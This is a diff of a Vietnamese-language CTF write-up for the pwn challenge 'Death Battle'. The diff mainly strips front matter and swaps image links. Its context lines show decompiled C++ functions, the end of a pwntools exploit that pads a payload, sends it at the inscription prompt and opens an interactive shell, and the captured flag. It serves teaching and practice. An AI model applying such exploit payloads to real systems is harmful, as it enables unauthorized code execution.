@@ -1,19 +1,3 @@
----
-title: Death Battle
-description: ''
-date: '2026-12-14T13:09:35.866Z'
-categories:
-  - Writeup
-writeup_group: CTF
-writeup_subgroup: WannaGame Freshman 2026
-tags:
-  - Pwn
-  - Medium
-cover: 'https://i.pinimg.com/736x/79/f8/12/79f81294cd18d71066a7132da0f7eece.jpg'
-math: false
-draft: false
-author: Hân
----
 # Death Battle
 
 ## Challenge description
@@ -21,7 +5,8 @@ author: Hân
 
 **Author:** Zac
 ## Solution
-![image](/images/post/2026/12/death-battle-1797257077058-esizb.png)
+<img width="765" height="197" alt="image" src="https://github.com/user-attachments/assets/ab3bd962-5014-46fd-9d2e-8ca02c2c9014" />
+
 ```C++
 int __fastcall main(int argc, const char **argv, const char **envp)
 {
@@ -66,7 +51,8 @@ __int64 choose_hero()
 }
 ```
 Về cơ bản, hàm này chỉ là chọn hero và không có lỗi gì cả.
-![image](/images/post/2026/12/death-battle-1797254053134-knm0y.png)
+<img width="1076" height="306" alt="image" src="https://github.com/user-attachments/assets/d97ac804-9014-411d-a257-dfda4af44600" />
+
 ```C++
 int __fastcall battle(__int64 a1, __int64 a2, const char *a3, int a4, int a5)
 {
@@ -229,5 +215,6 @@ payload = payload.ljust(0x68, b"\x00")
 p.sendafter(b"Write your champion's inscription:", payload)
 p.interactive()
 ```
-![image](/images/post/2026/12/death-battle-1797257343646-ib0on.png)
+<img width="582" height="747" alt="image" src="https://github.com/user-attachments/assets/7c54e5d6-3538-4fd3-bc6c-e3b948c475af" />
+
 flag: `W1{th3_l4st_ch4mp10n_st4nds}`
